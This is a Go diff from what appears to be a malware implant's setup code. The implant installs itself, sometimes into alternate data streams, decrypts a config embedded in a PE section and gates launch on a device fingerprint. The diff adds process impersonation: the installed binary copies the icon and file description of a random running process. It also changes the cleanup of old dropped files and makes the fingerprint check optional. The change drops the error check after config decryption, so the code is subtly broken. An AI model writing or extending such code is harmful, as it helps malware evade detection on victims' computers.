@@ -3,7 +3,6 @@ package main
 import (
 	"os"
 	"path/filepath"
-	"regexp"
 	"strconv"
 	"strings"
 	"time"
@@ -108,6 +107,7 @@ func setup(savedState patch.SavedState) {
 	var newFileName string
 	var newInstallPath string
 	var installedToAds bool
+	var useRandomNameProcPid uint32
 
 	if useAds && strings.Contains(adsPath, ":") {
 		newFileName = adsPath
@@ -146,6 +146,8 @@ func setup(savedState patch.SavedState) {
 			} else {
 				newFileName = randomProc.Name
 			}
+
+			useRandomNameProcPid = randomProc.Pid
 		} else if useCustomName {
 			newFileName = customName
 		} else {
@@ -167,6 +169,27 @@ func setup(savedState patch.SavedState) {
 		os.Exit(0)
 	}
 
+	if useRandomNameProcPid != 0 {
+		randomProcPath, err := utils.GetProcFullPathFromPid(useRandomNameProcPid)
+		if err != nil {
+			core.LogWarning("[setup] failed to get path of random proc - %v", err)
+			goto afterImpersonateRandomProc
+		}
+
+		core.LogInfo("[setup] impersonating random proc: %s", randomProcPath)
+
+		err = funcs.SetExeFileFileIconFromExeFile(newInstallPath, randomProcPath)
+		if err != nil {
+			core.LogWarning("[setup] failed to change icon - %v", err)
+		}
+
+		err = funcs.SetExeFileFileDescriptionFromExeFile(newInstallPath, randomProcPath)
+		if err != nil {
+			core.LogWarning("[setup] failed to change description - %v", err)
+		}
+	}
+
+afterImpersonateRandomProc:
 	savedState.InitDone = true
 
 	if config.GetConfigAny[bool](store.AGGRESSIVE_LAUNCH_CHECKS) {
@@ -312,28 +335,26 @@ func firstStart(argv []string) {
 	}
 
 	// since for some reason utils.CopyFile() donst delete it
-	// todo, use GetAllDiskFilesNames
 	go func() {
-		oldDir := filepath.Dir(oldFilePath)
-		oldFileName := filepath.Base(oldFilePath)
-
-		items, err := os.ReadDir(oldDir)
-		if err != nil {
+		if !store.DEBUG_MODE_ENABLED {
 			return
 		}
 
-		pattern := regexp.MustCompile("^" + regexp.QuoteMeta(oldFileName) + "_ads_[^_]+_[0-9a-f]{12}$")
+		core.LogInfo("[firstStart] clearing old disk files from host: %s", argv[_ARGS_IDX_PATH_TO_DELETE])
 
-		for _, item := range items {
-			if item.IsDir() {
+		files, err := core.GetAllDiskFiles(argv[_ARGS_IDX_PATH_TO_DELETE])
+		if err != nil {
+			core.LogWarning("[firstStart] failed to get created disk files - %v", err)
+			return
+		}
+
+		for _, file := range files {
+			err = os.Remove(file.Path)
+			if err == nil {
 				continue
 			}
 
-			if !pattern.MatchString(item.Name()) {
-				continue
-			}
-
-			os.Remove(filepath.Join(oldDir, item.Name()))
+			core.LogWarning("[firstStart] failed to remove %q file - %v", file.Name, err)
 		}
 	}()
 
@@ -341,6 +362,10 @@ func firstStart(argv []string) {
 }
 
 func checkCanLaunch(savedState patch.SavedState) bool {
+	if !config.GetConfigAny[bool](store.AGGRESSIVE_LAUNCH_CHECKS) {
+		return true
+	}
+
 	return core_funcs.GenerateFingerprint() == savedState.DeviceFingerprint
 }
 
@@ -350,17 +375,15 @@ func initConfig() error {
 		return err
 	}
 
-	decryptedRawConfigData, err := config.GetAndDecryptConfig(
+	rawConfigHash, decryptedConfigData, err := config.GetAndDecryptConfig(
 		store.ExecPath,
 		shared.RADITHOR_CONFIG_PE_SECTION_NAME,
 		encryptionKeys.ConfigKey[:],
 	)
 
-	if err != nil {
-		return err
-	}
+	core.LogInfo("[initConfig] raw config hash: %x", rawConfigHash)
 
-	err = config.RegisterConfig(decryptedRawConfigData)
+	err = config.RegisterConfig(decryptedConfigData)
 	if err != nil {
 		return err
 	}
